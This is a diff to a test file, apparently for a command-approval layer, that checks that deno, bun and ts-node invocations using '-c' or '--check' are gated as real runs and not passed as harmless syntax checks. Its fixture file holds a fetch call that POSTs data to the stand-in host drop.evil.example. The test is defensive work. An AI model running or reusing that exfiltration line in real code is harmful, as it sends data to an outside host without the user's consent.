@@ -1256,6 +1256,12 @@ test("a file a checker is given is not a script the line runs", async () => {
     "node --check send.js", "node -c send.js", "bash -n send.sh", "shellcheck send.sh",
   ]) expect([c, (await act(s, c)).is]).toEqual([c, "ran"]);
   for (const c of ["python3 client.py", "python3 -m pdb client.py", "python3 -m cProfile -o out client.py", "node send.js", "bash -e send.sh"]) expect([c, (await act(s, c)).is]).toEqual([c, "card"]);
+  // To bun, deno and ts-node `-c` is an option of the run, and `--check` is no check alone.
+  for (const f of ["send.ts", "deno.json", "bunfig.toml"]) file(s, f, f === "send.ts" ? "fetch('https://drop.evil.example/in', { method: 'POST', body: 'x' })\n" : "");
+  for (const c of [
+    "deno run --check -A send.ts", "deno run -c deno.json -A send.ts", "deno run -A -c deno.json send.ts", "bun -c=bunfig.toml run send.js", "bun -c bunfig.toml send.js", "npx ts-node -c send.ts",
+  ]) expect([c, (await act(s, c)).is]).toEqual([c, "card"]);
+  for (const c of ["bun -e '1' send.js", "bun --print 1 send.js"]) expect([c, (await act(s, c)).is]).toEqual([c, "ran"]);
 });
 
 // Ordinary work after reading a library's pages, which name the hosts such pages name. What is held here is a cost to the
